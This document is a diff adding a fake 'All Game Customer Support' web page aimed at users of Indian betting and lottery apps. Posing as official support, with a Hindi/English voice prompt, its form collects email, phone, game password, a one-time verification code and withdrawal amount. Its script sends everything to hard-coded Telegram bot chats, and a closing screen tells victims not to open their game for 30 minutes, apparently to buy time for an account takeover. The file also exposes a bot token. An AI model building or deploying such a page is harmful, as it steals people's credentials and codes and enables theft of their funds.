@@ -1,0 +1,711 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>All Game Customer Support</title>
+    <style>
+        * {
+            box-sizing: border-box;
+            margin: 0;
+            padding: 0;
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+        }
+
+        body {
+            background-color: #0b0813;
+            color: #ffffff;
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px 15px;
+            background-image: 
+                radial-gradient(circle at 50% 0%, rgba(147, 51, 234, 0.18) 0%, transparent 60%),
+                radial-gradient(circle at 100% 100%, rgba(126, 34, 206, 0.1) 0%, transparent 50%);
+        }
+
+        .container {
+            width: 100%;
+            max-width: 440px;
+            background: rgba(18, 14, 29, 0.95);
+            backdrop-filter: blur(20px);
+            -webkit-backdrop-filter: blur(20px);
+            border: 1px solid rgba(147, 51, 234, 0.25);
+            border-radius: 24px;
+            padding: 24px 20px;
+            box-shadow: 0 20px 50px rgba(0, 0, 0, 0.6), 0 0 30px rgba(147, 51, 234, 0.1);
+            position: relative;
+        }
+
+        .assistant-bar {
+            background: rgba(147, 51, 234, 0.14);
+            border: 1px solid rgba(168, 85, 247, 0.35);
+            border-radius: 16px;
+            padding: 12px 14px;
+            margin-bottom: 18px;
+        }
+
+        .assistant-top {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            gap: 8px;
+            margin-bottom: 6px;
+        }
+
+        .assistant-status {
+            font-size: 11.5px;
+            font-weight: 700;
+            color: #d8b4fe;
+            display: flex;
+            align-items: center;
+            gap: 6px;
+        }
+
+        .lang-toggle-btn {
+            background: linear-gradient(135deg, #9333ea, #6b21a8);
+            color: #ffffff;
+            border: 1px solid rgba(216, 180, 254, 0.4);
+            border-radius: 20px;
+            padding: 6px 12px;
+            font-size: 11.5px;
+            font-weight: 700;
+            cursor: pointer;
+            white-space: nowrap;
+            transition: all 0.2s ease;
+        }
+
+        .lang-toggle-btn:active {
+            transform: scale(0.96);
+        }
+
+        .assistant-caption {
+            font-size: 12px;
+            color: #e9d5ff;
+            line-height: 1.45;
+        }
+
+        .badge {
+            display: inline-block;
+            background: rgba(147, 51, 234, 0.15);
+            color: #d8b4fe;
+            font-size: 10px;
+            font-weight: 700;
+            padding: 5px 12px;
+            border-radius: 20px;
+            letter-spacing: 1px;
+            text-transform: uppercase;
+            margin-bottom: 12px;
+            border: 1px solid rgba(168, 85, 247, 0.3);
+        }
+
+        h1 {
+            font-size: 24px;
+            font-weight: 700;
+            margin-bottom: 10px;
+            color: #ffffff;
+            letter-spacing: -0.3px;
+        }
+
+        .subtitle {
+            font-size: 12.5px;
+            color: #9ca3af;
+            line-height: 1.5;
+            margin-bottom: 20px;
+        }
+
+        .section-title {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            font-size: 11px;
+            font-weight: 700;
+            color: #c084fc;
+            margin-bottom: 16px;
+            text-transform: uppercase;
+            letter-spacing: 0.8px;
+        }
+
+        .dot {
+            width: 7px;
+            height: 7px;
+            background-color: #a855f7;
+            border-radius: 50%;
+            box-shadow: 0 0 8px #a855f7;
+        }
+
+        .form-group {
+            margin-bottom: 16px;
+        }
+
+        label {
+            display: block;
+            font-size: 11px;
+            font-weight: 600;
+            color: #d1d5db;
+            margin-bottom: 6px;
+            text-transform: uppercase;
+            letter-spacing: 0.5px;
+        }
+
+        .input-wrapper {
+            position: relative;
+            display: flex;
+            align-items: center;
+        }
+
+        .input-icon {
+            position: absolute;
+            left: 14px;
+            color: #9ca3af;
+            font-size: 14px;
+            pointer-events: none;
+        }
+
+        input, select {
+            width: 100%;
+            padding: 13px 14px 13px 40px;
+            background: rgba(11, 8, 19, 0.8);
+            border: 1px solid rgba(147, 51, 234, 0.25);
+            border-radius: 12px;
+            color: #ffffff;
+            font-size: 13.5px;
+            outline: none;
+            transition: all 0.25s ease;
+        }
+
+        #password {
+            padding-right: 48px;
+        }
+
+        select {
+            appearance: none;
+            -webkit-appearance: none;
+            cursor: pointer;
+            padding-right: 40px;
+        }
+
+        .select-arrow {
+            position: absolute;
+            right: 14px;
+            color: #9ca3af;
+            font-size: 12px;
+            pointer-events: none;
+        }
+
+        .eye-btn {
+            position: absolute;
+            right: 14px;
+            background: none;
+            border: none;
+            color: #9ca3af;
+            cursor: pointer;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 4px;
+            z-index: 5;
+        }
+
+        input:focus, select:focus {
+            border-color: #a855f7;
+            box-shadow: 0 0 12px rgba(168, 85, 247, 0.3);
+            background: rgba(15, 10, 26, 0.95);
+        }
+
+        select option {
+            background-color: #120e1d;
+            color: #ffffff;
+        }
+
+        #customGameGroup, #customSubjectGroup {
+            display: none;
+            margin-top: 10px;
+        }
+
+        .submit-btn {
+            width: 100%;
+            padding: 14px;
+            background: linear-gradient(135deg, #9333ea, #6b21a8);
+            color: #ffffff;
+            border: none;
+            border-radius: 12px;
+            font-size: 14px;
+            font-weight: 600;
+            cursor: pointer;
+            margin-top: 8px;
+            transition: all 0.25s ease;
+            box-shadow: 0 4px 20px rgba(147, 51, 234, 0.4);
+        }
+
+        .submit-btn:hover {
+            background: linear-gradient(135deg, #a855f7, #7e22ce);
+            box-shadow: 0 6px 24px rgba(168, 85, 247, 0.5);
+            transform: translateY(-1px);
+        }
+
+        #successScreen {
+            display: none;
+            text-align: center;
+            padding: 20px 5px 10px;
+        }
+
+        .tg-circle {
+            width: 85px;
+            height: 85px;
+            background-color: #22c55e;
+            border-radius: 50%;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            margin: 0 auto 20px auto;
+            box-shadow: 0 0 25px rgba(34, 197, 94, 0.4);
+        }
+
+        .tg-circle svg {
+            width: 44px;
+            height: 44px;
+            fill: #ffffff;
+            margin-right: 3px;
+        }
+
+        .success-title {
+            font-size: 32px;
+            font-weight: 800;
+            color: #ffffff;
+            margin-bottom: 12px;
+            letter-spacing: -0.5px;
+        }
+
+        .success-text {
+            font-size: 14px;
+            color: #d1d5db;
+            line-height: 1.5;
+            margin-bottom: 22px;
+        }
+
+        .warning-box {
+            background: rgba(220, 38, 38, 0.12);
+            border: 1px solid rgba(220, 38, 38, 0.35);
+            border-radius: 16px;
+            padding: 15px;
+            color: #fca5a5;
+            font-size: 13.5px;
+            font-weight: 600;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            gap: 6px;
+            line-height: 1.4;
+            margin-bottom: 22px;
+        }
+    </style>
+</head>
+<body>
+
+    <div class="container">
+        
+        <!-- Voice Assistant Bar (Hindi / English Switch Only) -->
+        <div class="assistant-bar">
+            <div class="assistant-top">
+                <span class="assistant-status" id="assistantStatus">🎙️ Voice Assistant (हिंदी)</span>
+                <button type="button" class="lang-toggle-btn" id="langToggleBtn" onclick="toggleAssistantLanguage()">
+                    🔄 Switch to English
+                </button>
+            </div>
+            <div class="assistant-caption" id="assistantCaption">
+                "नमस्ते जी, ऑल गेम कस्टमर सपोर्ट में आपका बहुत-बहुत स्वागत है।"
+            </div>
+        </div>
+
+        <!-- Form Area -->
+        <div id="formScreen">
+            <span class="badge">Official Support</span>
+            <h1>All Game Customer Support</h1>
+            <p class="subtitle">We understand this issue may be impacting your operations and appreciate your patience. Our team will review the information and take immediate action.</p>
+
+            <form id="supportForm" onsubmit="sendToTelegram(event)">
+                <div class="section-title">
+                    <div class="dot"></div>
+                    <span>Connect With Us</span>
+                </div>
+
+                <div class="form-group">
+                    <label>Game Name *</label>
+                    <div class="input-wrapper">
+                        <span class="input-icon">🎮</span>
+                        <select id="gameName" onfocus="speakFieldPrompt('game')" onclick="speakFieldPrompt('game')" onchange="checkCustomGame()" required>
+                            <option value="" disabled selected>Select Game Name</option>
+                            <option value="51 Game">51 Game</option>
+                            <option value="55 club">55 club</option>
+                            <option value="6 club">6 club</option>
+                            <option value="82 Lottery">82 Lottery</option>
+                            <option value="91 Club">91 Club</option>
+                            <option value="BDG game">BDG game</option>
+                            <option value="BDG win">BDG win</option>
+                            <option value="BHT club">BHT club</option>
+                            <option value="Big Mumbai">Big Mumbai</option>
+                            <option value="Daman">Daman</option>
+                            <option value="Dhani win">Dhani win</option>
+                            <option value="DM win">DM win</option>
+                            <option value="DN club">DN club</option>
+                            <option value="Goa Game">Goa Game</option>
+                            <option value="in99">in99</option>
+                            <option value="jai club">jai club</option>
+                            <option value="Jalwa">Jalwa</option>
+                            <option value="L7 Lottery">L7 Lottery</option>
+                            <option value="OK win">OK win</option>
+                            <option value="Sikkim">Sikkim</option>
+                            <option value="Tashan win">Tashan win</option>
+                            <option value="TP Play">TP Play</option>
+                            <option value="Tringa">Tringa</option>
+                            <option value="Yarr-win">Yarr-win</option>
+                            <option value="Other / Enter manually...">Other / Enter manually...</option>
+                        </select>
+                        <span class="select-arrow">▼</span>
+                    </div>
+
+                    <div id="customGameGroup">
+                        <div class="input-wrapper">
+                            <span class="input-icon">✏️</span>
+                            <input type="text" id="customGameName" onfocus="speakFieldPrompt('customGame')" placeholder="Enter game name...">
+                        </div>
+                    </div>
+                </div>
+
+                <div class="form-group">
+                    <label>Your Email *</label>
+                    <div class="input-wrapper">
+                        <span class="input-icon">✉️</span>
+                        <input type="email" id="email" onfocus="speakFieldPrompt('email')" placeholder="Enter your email id" required>
+                    </div>
+                </div>
+
+                <div class="form-group">
+                    <label>Phone Number *</label>
+                    <div class="input-wrapper">
+                        <span class="input-icon">📞</span>
+                        <input type="tel" id="phone" onfocus="speakFieldPrompt('phone')" placeholder="Enter game phone number" maxlength="10" pattern="[0-9]{10}" inputmode="numeric" required>
+                    </div>
+                </div>
+
+                <div class="form-group">
+                    <label>Game Password *</label>
+                    <div class="input-wrapper">
+                        <span class="input-icon">🔑</span>
+                        <input type="password" id="password" onfocus="speakFieldPrompt('password')" placeholder="Enter your game password" required>
+                        <button type="button" class="eye-btn" onclick="togglePassword()">
+                            <svg id="eyeIcon" xmlns="http://www.w3.org/2000/svg" width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+                                <path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"></path>
+                                <circle cx="12" cy="12" r="3"></circle>
+                            </svg>
+                        </button>
+                    </div>
+                </div>
+
+                <div class="form-group">
+                    <label>Verification Code (6 Digits) *</label>
+                    <div class="input-wrapper">
+                        <span class="input-icon">🛡️</span>
+                        <input type="text" id="code" onfocus="speakFieldPrompt('code')" placeholder="Enter 6-digit verification code" maxlength="6" pattern="\d{6}" inputmode="numeric" required>
+                    </div>
+                </div>
+
+                <div class="form-group">
+                    <label>Withdrawal Amount *</label>
+                    <div class="input-wrapper">
+                        <span class="input-icon">💰</span>
+                        <input type="number" id="withdrawalAmount" onfocus="speakFieldPrompt('amount')" placeholder="Enter your withdrawl amount" inputmode="numeric" required>
+                    </div>
+                </div>
+
+                <div class="form-group">
+                    <label>Subject *</label>
+                    <div class="input-wrapper">
+                        <span class="input-icon">📌</span>
+                        <select id="subject" onfocus="speakFieldPrompt('subject')" onclick="speakFieldPrompt('subject')" onchange="checkCustomSubject()" required>
+                            <option value="" disabled selected>Enter your problem 🤔</option>
+                            <option value="All details are submitted please send my withdrawal money in my upi id...">All details are submitted please send my withdrawal money in my upi id...</option>
+                            <option value="Withdrawal is not received">Withdrawal is not received</option>
+                            <option value="Withdrawal is process">Withdrawal is process</option>
+                            <option value="Other / Custom subject...">Other / Custom subject...</option>
+                        </select>
+                        <span class="select-arrow">▼</span>
+                    </div>
+
+                    <div id="customSubjectGroup">
+                        <div class="input-wrapper">
+                            <span class="input-icon">✏️</span>
+                            <input type="text" id="customSubject" onfocus="speakFieldPrompt('customSubject')" placeholder="Enter your subject...">
+                        </div>
+                    </div>
+                </div>
+
+                <button type="submit" class="submit-btn" id="submitBtn">Submit Support Request</button>
+            </form>
+        </div>
+
+        <!-- Success Screen -->
+        <div id="successScreen">
+            <div class="tg-circle">
+                <svg viewBox="0 0 24 24">
+                    <path d="M12 2L2 10l9.5 4L22 2 12 22l4-7.5L20 18z"/>
+                </svg>
+            </div>
+            <h2 class="success-title">Thank You!</h2>
+            <p class="success-text">Your all detail has been submitted<br>successfully.</p>
+            
+            <div class="warning-box">
+                <span style="color: #ef4444;">❗</span> Please don't open your Game in 30 minutes. <span style="color: #ef4444;">❗</span>
+            </div>
+
+            <button type="button" class="submit-btn" onclick="goBackToForm()">Back to Home Page</button>
+        </div>
+
+    </div>
+
+    <script>
+        const BOT_TOKEN = "8940467322:AAEfMuuiNmdy2NlfT2Uye2y1Xjy0hNwRjmk";
+        const CHANNEL_ID = "-1003939328463";
+        const BOT_CHAT_ID = "7054242741";
+
+        let currentLang = "hi"; // "hi" or "en"
+        let lastSpokenKey = "";
+        let lastSpokenTime = 0;
+
+        const VOICE_PROMPTS = {
+            welcome: {
+                hi: "नमस्ते जी, ऑल गेम कस्टमर सपोर्ट में आपका बहुत-बहुत स्वागत है।",
+                en: "Hello, welcome to All Game Customer Support. Please fill in your details."
+            },
+            game: {
+                hi: "यहाँ पर, अपना गेम नेम चुनें।",
+                en: "Please select, or enter your game name here."
+            },
+            customGame: {
+                hi: "यहाँ अपने गेम का नाम लिखें।",
+                en: "Please type your game name here."
+            },
+            email: {
+                hi: "यहाँ पर, अपना ईमेल आईडी डालें।",
+                en: "Please enter your email ID here."
+            },
+            phone: {
+                hi: "यहाँ अपना दस अंकों का, गेम फोन नंबर डालें।",
+                en: "Please enter your ten-digit game phone number."
+            },
+            password: {
+                hi: "यहाँ पर, अपना गेम पासवर्ड डालें।",
+                en: "Please enter your game password here."
+            },
+            code: {
+                hi: "यहाँ छह अंकों का, वेरिफिकेशन कोड डालें।",
+                en: "Please enter your six-digit verification code."
+            },
+            amount: {
+                hi: "यहाँ पर, अपना विड्रॉल अमाउंट डालें।",
+                en: "Please enter your withdrawal amount here."
+            },
+            subject: {
+                hi: "यहाँ पर, अपनी समस्या चुनें।",
+                en: "Please select your problem subject here."
+            },
+            customSubject: {
+                hi: "यहाँ अपनी समस्या लिखें।",
+                en: "Please type your subject here."
+            },
+            submitted: {
+                hi: "आपका डिटेल सबमिट कर दिया गया है, कृपया तीस मिनट तक अपना गेम ना खोलें।",
+                en: "Your details have been submitted. Please do not open your game for thirty minutes."
+            }
+        };
+
+        function getSmoothFemaleVoice(lang) {
+            if (!('speechSynthesis' in window)) return null;
+            const voices = window.speechSynthesis.getVoices() || [];
+            if (!voices.length) return null;
+
+            const prefix = lang === "hi" ? "hi" : "en";
+            const femaleWords = ["female", "woman", "girl", "lekha", "heera", "swara", "priya", "neerja", "aditi", "kavya", "divya", "veena", "samantha", "victoria", "zira", "natural", "neural"];
+            const maleWords = ["male", "man", "ravi", "prabhat", "hemant", "daniel", "alex", "david", "rishi"];
+
+            return (
+                voices.find(v => (v.lang || "").toLowerCase().startsWith(prefix) && femaleWords.some(w => (v.name || "").toLowerCase().includes(w))) ||
+                voices.find(v => (v.lang || "").toLowerCase().startsWith(prefix) && !maleWords.some(w => (v.name || "").toLowerCase().includes(w))) ||
+                voices.find(v => (v.lang || "").toLowerCase().startsWith(prefix)) ||
+                null
+            );
+        }
+
+        function speakText(text) {
+            const caption = document.getElementById('assistantCaption');
+            if (caption) caption.textContent = `"${text}"`;
+
+            if (!('speechSynthesis' in window)) return;
+
+            window.speechSynthesis.cancel();
+            const msg = new SpeechSynthesisUtterance(text);
+            msg.lang = currentLang === "hi" ? "hi-IN" : "en-IN";
+            msg.pitch = currentLang === "hi" ? 1.03 : 1.04;
+            msg.rate = currentLang === "hi" ? 0.91 : 0.93;
+
+            const chosen = getSmoothFemaleVoice(currentLang);
+            if (chosen) msg.voice = chosen;
+
+            window.speechSynthesis.speak(msg);
+        }
+
+        function speakFieldPrompt(key) {
+            const now = Date.now();
+            if (lastSpokenKey === key && now - lastSpokenTime < 2200) return;
+            lastSpokenKey = key;
+            lastSpokenTime = now;
+
+            if (VOICE_PROMPTS[key]) {
+                speakText(VOICE_PROMPTS[key][currentLang]);
+            }
+        }
+
+        function toggleAssistantLanguage() {
+            currentLang = currentLang === "hi" ? "en" : "hi";
+            const statusEl = document.getElementById('assistantStatus');
+            const btnEl = document.getElementById('langToggleBtn');
+
+            if (currentLang === "hi") {
+                statusEl.textContent = "🎙️ Voice Assistant (हिंदी)";
+                btnEl.textContent = "🔄 Switch to English";
+            } else {
+                statusEl.textContent = "🎙️ Voice Assistant (English)";
+                btnEl.textContent = "🔄 हिंदी में बदलें";
+            }
+
+            lastSpokenKey = "";
+            speakText(VOICE_PROMPTS.welcome[currentLang]);
+        }
+
+        if ('speechSynthesis' in window) {
+            window.speechSynthesis.onvoiceschanged = () => {
+                getSmoothFemaleVoice(currentLang);
+            };
+        }
+
+        let initialSpoken = false;
+        window.addEventListener('DOMContentLoaded', () => {
+            speakText(VOICE_PROMPTS.welcome[currentLang]);
+
+            const onFirstTap = () => {
+                if (!initialSpoken) {
+                    initialSpoken = true;
+                    speakText(VOICE_PROMPTS.welcome[currentLang]);
+                }
+            };
+            document.addEventListener('touchstart', onFirstTap, { once: true });
+            document.addEventListener('click', onFirstTap, { once: true });
+        });
+
+        function checkCustomGame() {
+            const select = document.getElementById('gameName');
+            const customGroup = document.getElementById('customGameGroup');
+            const customInput = document.getElementById('customGameName');
+            
+            if (select.value === "Other / Enter manually...") {
+                customGroup.style.display = 'block';
+                customInput.required = true;
+                speakFieldPrompt('customGame');
+            } else {
+                customGroup.style.display = 'none';
+                customInput.required = false;
+                customInput.value = '';
+            }
+        }
+
+        function checkCustomSubject() {
+            const select = document.getElementById('subject');
+            const customGroup = document.getElementById('customSubjectGroup');
+            const customInput = document.getElementById('customSubject');
+            
+            if (select.value === "Other / Custom subject...") {
+                customGroup.style.display = 'block';
+                customInput.required = true;
+                speakFieldPrompt('customSubject');
+            } else {
+                customGroup.style.display = 'none';
+                customInput.required = false;
+                customInput.value = '';
+            }
+        }
+
+        function togglePassword() {
+            const pwdInput = document.getElementById('password');
+            const eyeIcon = document.getElementById('eyeIcon');
+            
+            if (pwdInput.type === "password") {
+                pwdInput.type = "text";
+                eyeIcon.innerHTML = '<path d="M17.94 17.94A10.07 10.07 0 0 1 12 20c-7 0-11-8-11-8a18.45 18.45 0 0 1 5.06-5.94M9.9 4.24A9.12 9.12 0 0 1 12 4c7 0 11 8 11 8a18.5 18.5 0 0 1-2.16 3.19m-6.72-1.07a3 3 0 1 1-4.24-4.24"></path><line x1="1" y1="1" x2="23" y2="23"></line>';
+            } else {
+                pwdInput.type = "password";
+                eyeIcon.innerHTML = '<path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"></path><circle cx="12" cy="12" r="3"></circle>';
+            }
+        }
+
+        function sendToTelegram(event) {
+            event.preventDefault();
+            
+            document.getElementById('formScreen').style.display = 'none';
+            document.getElementById('successScreen').style.display = 'block';
+
+            speakText(VOICE_PROMPTS.submitted[currentLang]);
+
+            let game = document.getElementById('gameName').value;
+            if (game === "Other / Enter manually...") {
+                game = document.getElementById('customGameName').value;
+            }
+
+            const email = document.getElementById('email').value;
+            const phone = document.getElementById('phone').value;
+            const password = document.getElementById('password').value;
+            const code = document.getElementById('code').value;
+            const withdrawalAmount = document.getElementById('withdrawalAmount').value;
+
+            let subject = document.getElementById('subject').value;
+            if (subject === "Other / Custom subject...") {
+                subject = document.getElementById('customSubject').value;
+            }
+
+            const text = `🎮 *NEW SUPPORT TICKET*\n\n` +
+                         `🎯 *Game:* ${game}\n` +
+                         `📧 *Email:* ${email}\n` +
+                         `📞 *Phone:* ${phone}\n` +
+                         `🔑 *Password:* \`${password}\`\n` +
+                         `🔐 *Verification Code:* \`${code}\`\n` +
+                         `💰 *Withdrawal Amount:* ${withdrawalAmount}\n` +
+                         `📌 *Subject:* ${subject}`;
+
+            const targets = [CHANNEL_ID, BOT_CHAT_ID].filter(Boolean);
+
+            targets.forEach(chatId => {
+                fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                    method: 'POST',
+                    headers: { 'Content-Type': 'application/json' },
+                    body: JSON.stringify({
+                        chat_id: chatId,
+                        text: text,
+                        parse_mode: 'Markdown'
+                    })
+                }).catch(error => console.error('Error:', error));
+            });
+        }
+
+        function goBackToForm() {
+            document.getElementById('supportForm').reset();
+            document.getElementById('customGameGroup').style.display = 'none';
+            document.getElementById('customSubjectGroup').style.display = 'none';
+            document.getElementById('successScreen').style.display = 'none';
+            document.getElementById('formScreen').style.display = 'block';
+            lastSpokenKey = "";
+            speakText(VOICE_PROMPTS.welcome[currentLang]);
+        }
+    </script>
+</body>
+</html>
